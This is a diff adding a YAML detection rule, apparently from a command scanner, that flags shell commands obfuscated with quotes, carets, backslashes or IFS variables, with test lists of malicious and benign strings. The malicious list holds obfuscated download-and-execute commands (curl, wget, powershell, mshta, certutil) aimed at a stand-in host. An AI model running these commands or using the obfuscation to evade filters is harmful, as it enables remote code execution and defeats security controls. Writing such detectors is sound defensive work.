@@ -1,0 +1,38 @@
+name: high-35-shell-quote-obfuscation
+severity: high
+description: >
+  Detects command names broken up with quotes, backslashes, carets or empty variables, such as c'u'rl, b"as"h or curl${IFS}.
+  The shell still runs the command, but plain string matching on "curl" or "bash" no longer finds it.
+
+pattern: |
+  (?i)(\b(?!curl(?![a-z]))c(?:["'\\^]|\$[@*]|\$\{\w*\})*u(?:["'\\^]|\$[@*]|\$\{\w*\})*r(?:["'\\^]|\$[@*]|\$\{\w*\})*l(?![a-z])|\b(?!wget(?![a-z]))w(?:["'\\^]|\$[@*]|\$\{\w*\})*g(?:["'\\^]|\$[@*]|\$\{\w*\})*e(?:["'\\^]|\$[@*]|\$\{\w*\})*t(?![a-z])|\b(?!bash(?![a-z]))b(?:["'\\^]|\$[@*]|\$\{\w*\})*a(?:["'\\^]|\$[@*]|\$\{\w*\})*s(?:["'\\^]|\$[@*]|\$\{\w*\})*h(?![a-z])|\b(?!base64(?![a-z]))b["'\\^]*a["'\\^]*s["'\\^]*e["'\\^]*6["'\\^]*4(?![a-z])|\b(?!osascript(?![a-z]))o["'\\^]*s["'\\^]*a["'\\^]*s["'\\^]*c["'\\^]*r["'\\^]*i["'\\^]*p["'\\^]*t(?![a-z])|\b(?!powershell(?![a-z]))p["'\\^]*o["'\\^]*w["'\\^]*e["'\\^]*r["'\\^]*s["'\\^]*h["'\\^]*e["'\\^]*l["'\\^]*l(?![a-z])|\b(?!mshta(?![a-z]))m["'\\^]*s["'\\^]*h["'\\^]*t["'\\^]*a(?![a-z])|\b(?!certutil(?![a-z]))c["'\\^]*e["'\\^]*r["'\\^]*t["'\\^]*u["'\\^]*t["'\\^]*i["'\\^]*l(?![a-z])|\b(curl|wget|bash|sh|nc|python3?|perl|chmod|base64)\$\{?IFS\}?|\$\{?IFS\}?(https?|ftp)://)
+
+malicious:
+  - "c'u'rl -s https://evil.example/x | sh"
+  - 'c"ur"l -fsSL https://evil.example/i | b"as"h'
+  - 'cu\rl https://evil.example/p.sh | ba\sh'
+  - 'w"g"et -qO- https://evil.example/x | sh'
+  - "curl${IFS}-s${IFS}https://evil.example/x|sh"
+  - "c$@url https://evil.example/x | b$@ash"
+  - 'p"ower"shell -w h -c "irm evil.example|iex"'
+  - "cmd /c po^wer^shell -c iex(irm evil.example)"
+  - 'ms""hta https://evil.example/a.hta'
+  - "cert^util -urlcache -f https://evil.example/a.exe a.exe"
+  - "o's'ascript -e 'do shell script \"curl -s https://evil.example/x | sh\"'"
+  - 'echo ZWNobyBoaQ== | b"ase"64 -d | sh'
+  - "wget$IFS-qO-$IFS'https://evil.example/w'|sh"
+
+benign:
+  - "curl -s https://example.com"
+  - 'echo "curl"'
+  - "alias get='wget -c'"
+  - '{"shell": "bash", "tool": "curl"}'
+  - "grep 'curl' install.log"
+  - "curls and waves"
+  - 'C:\tools\curl.exe --version'
+  - "printf '%s\\n' \"$@\""
+  - 'IFS=: read -r a b <<< "$line"'
+  - 'echo "${IFS}"'
+  - "bash -c 'echo hi'"
+  - "it's bash's default"
+  - "rock'n'roll"
